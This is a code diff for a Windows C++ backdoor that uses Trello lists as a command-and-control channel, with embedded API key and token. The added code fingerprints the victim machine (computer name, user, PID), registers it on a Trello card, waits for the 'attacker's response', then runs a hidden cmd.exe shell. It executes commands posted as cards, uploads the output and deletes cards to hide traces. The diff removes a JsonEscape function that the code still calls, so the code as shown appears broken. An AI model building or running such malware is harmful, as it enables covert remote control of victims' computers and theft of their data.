@@ -8,7 +8,8 @@
 #include <iostream>
 #include <vector>
 #include <string>
-#pragma comment(linker, "/SUBSYSTEM:WINDOWS")
+#include <windows.h>
+// #pragma comment(linker, "/SUBSYSTEM:WINDOWS")
 
 // --- Configuration (embed these in your payload) ---
 
@@ -17,11 +18,11 @@ const std::string API_KEY  = "a2375382ce03d69998c5f008cea2d7fa";
 // TOKEN: this is your Trello user token, which allows access to your boards and lists
 const std::string TOKEN    = "ATTA2fca34e54d2c1c8c415d35b806fd182c0ac1f2b5f92e555c4f0c53b3df5c75e4B1BBAEDA";
 // BOARD_ID: this is the ID of the board where you want to manage cards
-const std::string BOARD_ID = "sIW51uJ8";
+const std::string BOARD_ID = "6a6ca45a299da9a935611c82";
 // COMMANDS_LIST_ID: this is the ID of the list where you will post commands
 const std::string COMMANDS_LIST_ID = "6a6ca4a36f0fdda9c3e26595";
 // RESULTS_LIST_ID: this is the ID of the list where you will fetch results
-const std::string RESULTS_LIST_ID  = "6a6cb0d238443b157e6481cc";
+const std::string RESULTS_LIST_ID  = "6a7590bd3bc472c4c06ab974";
 
 
 // --- Global session handles ---
@@ -44,32 +45,6 @@ std::wstring BuildPath(const std::string& endpoint) {
     else
         full += "?key=" + API_KEY + "&token=" + TOKEN;
     return std::wstring(full.begin(), full.end());
-}
-
-std::string JsonEscape(const std::string& s) {
-    // same as before
-    std::string out;
-    out.reserve(s.size() + 10);
-    for (char c : s) {
-        switch (c) {
-            case '"':  out += "\\\""; break;
-            case '\\': out += "\\\\"; break;
-            case '\b': out += "\\b";  break;
-            case '\f': out += "\\f";  break;
-            case '\n': out += "\\n";  break;
-            case '\r': out += "\\r";  break;
-            case '\t': out += "\\t";  break;
-            default:
-                if ((unsigned char)c < 0x20) {
-                    char buf[8];
-                    snprintf(buf, sizeof(buf), "\\u%04x", (unsigned char)c);
-                    out += buf;
-                } else {
-                    out += c;
-                }
-        }
-    }
-    return out;
 }
 
 // [NEW] Start a persistent cmd.exe and set up pipes
@@ -232,7 +207,7 @@ std::string FeedCommand(const std::string& cmd) {
     return output;
 }
 
-void PostResults(const std::string& command, const std::string& result) {
+void PostResults(const std::string& command, const std::string& result, const std::string& RESULTS_LIST_ID) {
     // 1. Build JSON body
     std::string jsonBody =
         "{\"idList\":\"" + JsonEscape(RESULTS_LIST_ID) +
@@ -256,9 +231,122 @@ void DeleteCommandCard(const std::string& cardId) {
     HttpDelete(L"api.trello.com", wDeletePath.c_str());
 }
 
+std::string GetSystemName() {
+    char buf[MAX_COMPUTERNAME_LENGTH + 1];
+    DWORD size = sizeof(buf);
+    GetComputerNameA(buf, &size);
+    return std::string(buf);
+}
+
+std::string GetUserName() {
+    char buf[256];
+    DWORD size = sizeof(buf);
+    GetUserNameA(buf, &size);
+    return std::string(buf);
+}
+
+std::string GetPID() {
+    return std::to_string(GetCurrentProcessId());
+}
+
+// Posts system configuration to the registration inbox (RESULTS_LIST_ID)
+// Returns the Trello card ID if successful, empty string otherwise.
+std::string PostSystemConfig(const std::string& sysName,
+                            const std::string& userName,
+                            const std::string& pid) {
+    // 1. Build the card name: systemName|userName|pid
+    std::string cardName = sysName + "|" + userName + "|" + pid;
+
+    // 2. Construct JSON body (description can be empty or contain extra info)
+    std::string jsonBody =
+        "{\"idList\":\"" + JsonEscape(RESULTS_LIST_ID) +
+        "\",\"name\":\"" + JsonEscape(cardName) +
+        "\",\"desc\":\"\"}";   // or add machine details here
+
+    // 3. POST the card
+    std::string urlPath = "/1/cards?key=" + API_KEY + "&token=" + TOKEN;
+    std::wstring wUrlPath(urlPath.begin(), urlPath.end());
+    std::string response = HttpPost(L"api.trello.com", wUrlPath.c_str(), jsonBody);
+
+    // 4. Extract and return the card's ID from the JSON response
+    size_t pos = response.find("\"id\":\"");
+    if (pos != std::string::npos) {
+        pos += 6;                           // skip `"id":"`
+        size_t end = response.find("\"", pos);
+        if (end != std::string::npos)
+            return response.substr(pos, end - pos);
+    }
+    return "";   // failure
+}
+
 // --- Main loop (modified) ---
-int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int) {
-    while (true) {
+
+//int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int) {
+int main() {
+
+    std::string sysName  = GetSystemName();
+    std::string userName = GetUserName();
+    std::string pid      = GetPID();
+
+    std::string myCardId = PostSystemConfig(sysName, userName, pid);
+    if (myCardId.empty()) {
+        // Handle error – maybe retry later
+        Sleep(5000);
+        return 1;
+    }
+    // myCardId now contains the Trello card ID of this target's registration card.
+    std::cout << "[+] Registration card posted: " << myCardId << std::endl;
+
+    // 3. Wait for the attacker’s response
+    std::string cmdListId, resListId;
+    bool gotLists = false;
+    while (!gotLists) {
+        // Poll the registration inbox (RESULTS_LIST_ID)
+        std::string listPath = "/1/lists/" + RESULTS_LIST_ID + "/cards?filter=open";
+        std::wstring wListPath = BuildPath(listPath);
+        std::wcout << L"List Path: " << wListPath << std::endl;
+        std::string cardsJson = HttpGet(L"api.trello.com", wListPath.c_str());
+        std::wcout << L"List Path: " << wListPath << std::endl;
+        if (cardsJson.empty()) {
+            Sleep(5000);
+            continue;
+        }
+        Sleep(5000);
+
+        auto cardIds   = JsonExtractArrayStrings(cardsJson, "id");
+        auto cardNames = JsonExtractArrayStrings(cardsJson, "name");
+        auto cardDescs = JsonExtractArrayStrings(cardsJson, "desc");
+
+        for (size_t i = 0; i < cardIds.size(); ++i) {
+            // Look for response card: "!response <ourCardId>"
+            std::string expectedName = "!response " + myCardId;
+            if (cardNames[i] == expectedName) {
+                // Parse the description to get list IDs
+                std::string desc = cardDescs[i];
+                // Simple extraction (assumes JSON object with cmdListId and resListId)
+                size_t p1 = desc.find("\"cmdListId\":\"");
+                size_t p2 = desc.find("\"resListId\":\"");
+                if (p1 != std::string::npos && p2 != std::string::npos) {
+                    p1 += 13;
+                    size_t e1 = desc.find("\"", p1);
+                    cmdListId = desc.substr(p1, e1 - p1);
+                    p2 += 13;
+                    size_t e2 = desc.find("\"", p2);
+                    resListId = desc.substr(p2, e2 - p2);
+
+                    // Delete both the response and our original registration card
+                    DeleteCommandCard(cardIds[i]);      // response card
+                    DeleteCommandCard(myCardId);        // our own registration card
+
+                    gotLists = true;
+                }
+                break;
+            }
+        }
+    }
+    // Now we have cmdListId and resListId, we can start the interactive shell session
+
+    while (false) {  // Change to true for persistent polling
         // Polling: The while (true) loop keeps the program running indefinitely.
 
         // Fetching Tasks: Every iteration constructs an HTTP GET request to Trello's API to fetch open cards from the specified list (COMMANDS_LIST_ID).
@@ -266,7 +354,7 @@ int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int) {
         // Error / Empty Check: If cardsJson returns empty (e.g., due to a network error or empty list), the application sleeps for 5 seconds using std::this_thread::sleep_for and restarts the loop.
 
         std::cout << "[*] Polling for commands...\n";
-        std::string listPath = "/1/lists/" + COMMANDS_LIST_ID + "/cards?filter=open";
+        std::string listPath = "/1/lists/" + cmdListId + "/cards?filter=open";
         std::wstring wListPath = BuildPath(listPath);
         std::string cardsJson = HttpGet(L"api.trello.com", wListPath.c_str());
         if (cardsJson.empty()) {
@@ -291,21 +379,21 @@ int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int) {
             if (command == "!session_start") {
                 if (!g_sessionActive) {
                     if (StartSession()) {
-                        PostResults("!session_start", "Session started.");
+                        PostResults("!session_start", "Session started.", resListId);
                     } else {
-                        PostResults("!session_start", "Failed to start session.");
+                        PostResults("!session_start", "Failed to start session.", resListId);
                     }
                 } else {
-                    PostResults("!session_start", "Session already active.");
+                    PostResults("!session_start", "Session already active.", resListId);
                 }
                 DeleteCommandCard(cmdId);
             }
             else if (command == "!session_stop") {
                 if (g_sessionActive) {
                     StopSession();
-                    PostResults("!session_stop", "Session stopped.");
+                    PostResults("!session_stop", "Session stopped.", resListId);
                 } else {
-                    PostResults("!session_stop", "No active session.");
+                    PostResults("!session_stop", "No active session.", resListId);
                 }
                 DeleteCommandCard(cmdId);
             }
@@ -318,7 +406,7 @@ int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int) {
                     StopSession();
                     result += "\n[Shell terminated unexpectedly]";
                 }
-                PostResults(command, result);
+                PostResults(command, result, resListId);
                 DeleteCommandCard(cmdId);
             }
         }
